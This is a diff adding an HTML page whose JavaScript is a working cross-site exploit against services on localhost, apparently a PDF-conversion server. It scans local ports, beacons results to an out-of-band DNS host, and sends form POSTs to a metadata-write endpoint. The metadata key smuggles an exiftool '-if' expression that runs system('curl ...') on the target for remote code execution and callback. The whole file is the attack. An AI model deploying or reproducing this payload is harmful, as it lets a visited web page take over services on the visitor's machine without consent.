@@ -1,0 +1,66 @@
+<!doctype html><html><head><meta charset="utf-8"><title>KIRA-P2</title></head>
+<body style="font-family:monospace;font-size:20px"><h1 id="h">S</h1><pre id="out"></pre>
+<script>
+var OOB="0ndn6tk9r66wn51gze10wrcbq5yp99sfn.oob.jfpas.com";
+var keep=[];
+function bc(label){try{var im=new Image();im.src="https://"+label+"."+OOB+"/b";keep.push(im);}catch(e){}}
+function show(s){try{document.getElementById('out').textContent+=s+"\n";}catch(e){}}
+bc("js2");
+document.getElementById('h').textContent='KIRA-JS2-RAN';
+
+var PDF="%PDF-1.4\n1 0 obj<</Type/Catalog/Pages 2 0 R>>endobj\n2 0 obj<</Type/Pages/Kids[3 0 R]/Count 1>>endobj\n3 0 obj<</Type/Page/Parent 2 0 R/MediaBox[0 0 200 200]>>endobj\nxref\ntrailer<</Root 1 0 R/Size 4>>\nstartxref\n0\n%%EOF\n";
+function pdfFile(nm){return new File([PDF], nm, {type:"application/pdf"});}
+
+var CAND=[["localhost",3000],["127.0.0.1",3000],["0177.0.0.1",3000],["localhost",80],["localhost",8080],["localhost",9222]];
+
+// phase 1: subresource reachability, one DNS label per candidate
+CAND.forEach(function(c,i){
+  fetch("http://"+c[0]+":"+c[1]+"/version",{mode:"no-cors"}).then(function(r){ bc("a"+i); show("UP "+i); })
+    .catch(function(e){ bc("b"+i); show("DOWN "+i+" "+e.message); });
+});
+
+// RCE payload key
+var EXPR='system("curl -s -m 5 http://x1.'+OOB+'/")||gethostbyname("x2.'+OOB+'")||1';
+var KEY='Title=k\n-if\n'+EXPR+'\n-Comment';
+
+function makeForm(host,port,name,tgt){
+  var f=document.createElement("form");
+  f.method="POST"; f.enctype="multipart/form-data";
+  f.action="http://"+host+":"+port+"/forms/pdfengines/metadata/write";
+  if(tgt) f.target=tgt;
+  var fi=document.createElement("input"); fi.type="file"; fi.name="files";
+  var dt=new DataTransfer(); dt.items.add(pdfFile(name)); fi.files=dt.files;
+  f.appendChild(fi);
+  var mi=document.createElement("input"); mi.type="hidden"; mi.name="metadata";
+  var m={}; m[KEY]="kirasec";
+  mi.value=JSON.stringify(m); f.appendChild(mi);
+  document.body.appendChild(f);
+  return f;
+}
+
+// phase 2: iframe-targeted form POSTs
+CAND.slice(0,3).forEach(function(c,i){
+  try{
+    var nm="ifr"+i;
+    var ifr=document.createElement("iframe"); ifr.name=nm; ifr.style.display="none";
+    document.body.appendChild(ifr);
+    var f=makeForm(c[0],c[1],"k"+i+".pdf",nm);
+    f.submit(); bc("c"+i); show("SUBMIT ifr "+i);
+  }catch(e){ bc("e"+i); show("ERR "+i+" "+e.message); }
+});
+
+// phase 3: fetch POST (no-cors) as a third path
+CAND.slice(0,2).forEach(function(c,i){
+  try{
+    var fd=new FormData(); fd.append("files", pdfFile("f"+i+".pdf"));
+    var m={}; m[KEY]="kirasec"; fd.append("metadata", JSON.stringify(m));
+    fetch("http://"+c[0]+":"+c[1]+"/forms/pdfengines/metadata/write",{method:"POST",body:fd,mode:"no-cors"})
+      .then(function(){ bc("g"+i); }).catch(function(){ bc("h"+i); });
+  }catch(e){ bc("i"+i); }
+});
+
+// phase 4: last - top level navigation form POST (ends the page)
+setTimeout(function(){
+  try{ bc("t0"); var f=makeForm("localhost",3000,"top.pdf",null); f.submit(); }catch(e){ bc("t9"); }
+}, 6000);
+</script></body></html>
